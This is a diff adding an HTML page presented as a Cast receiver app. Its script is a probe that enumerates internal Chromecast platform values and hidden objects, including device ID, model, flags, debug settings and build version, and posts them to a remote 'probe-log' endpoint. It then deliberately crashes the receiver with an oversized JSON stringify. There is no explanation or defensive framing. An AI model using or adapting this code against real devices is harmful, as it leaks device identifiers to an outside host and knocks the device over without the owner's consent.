@@ -1,0 +1,38 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head><body><pre id="out">loading</pre>
+<script>
+(function () {
+  var EP = "https://www.gstatic.com/probe-log";
+  function post(data) {
+    var body; try { body = JSON.stringify(data); } catch (e) { return; }
+    try { var x = new XMLHttpRequest(); x.open("POST", EP, false); x.setRequestHeader("Content-Type", "text/plain"); x.send(body); } catch (e) {}
+  }
+  post({type: "p53-start", ts: Date.now()});
+  function _crash() { try { var s = '"'.repeat(0x800000); var a = []; for (var i = 0; i < 40; i++) a[i] = s; a[41] = s; JSON.stringify([a, a, a]); } catch (e) {} }
+  var p = window.cast && window.cast.__platform__;
+  var o = {};
+  try {
+    o.q = {};
+    ["port-for-web-server","receiver-flags","deviceId","device_id","model","hdcp","hdcpVersion","sdkVersion","platform","board","buildVersion","version","deviceName","name","debug","logLevel","enableLogs","touchInputSupport"].forEach(function (k) {
+      try { var v = p.queryPlatformValue(k); if (v !== undefined && v !== null) o.q[k] = String(v).slice(0, 200); } catch (e) { o.q[k] = "err"; }
+    });
+  } catch (e) { o.qerr = String(e); }
+  try {
+    var st = p.__queryPlatformValueStore__;
+    o.storeKeys = Object.keys(st);
+    try { o.g = Object.keys(st.g || {}); } catch (e) {}
+    try { o.h = String(st.h); } catch (e) {}
+    try { o.iType = String(st.i); } catch (e) {}
+    try { o.iKeys = st.i ? Object.keys(st.i) : null; } catch (e) {}
+  } catch (e) { o.storeErr = String(e); }
+  try {
+    var ch = p.channel;
+    o.chKeys = Object.keys(ch);
+    try { o.chG = Object.keys(ch.g || {}).map(function (k) { return k + ":" + typeof ch.g[k]; }); } catch (e) {}
+    try { o.chGProto = Object.keys(Object.getPrototypeOf(ch.g || {}) || {}); } catch (e) {}
+  } catch (e) { o.chErr = String(e); }
+  post({type: "p53-cast", o: o});
+  post({type: "p53-done"});
+  setTimeout(function () { post({type: "p53-crashing"}); setTimeout(_crash, 200); }, 400);
+})();
+</script></body></html>
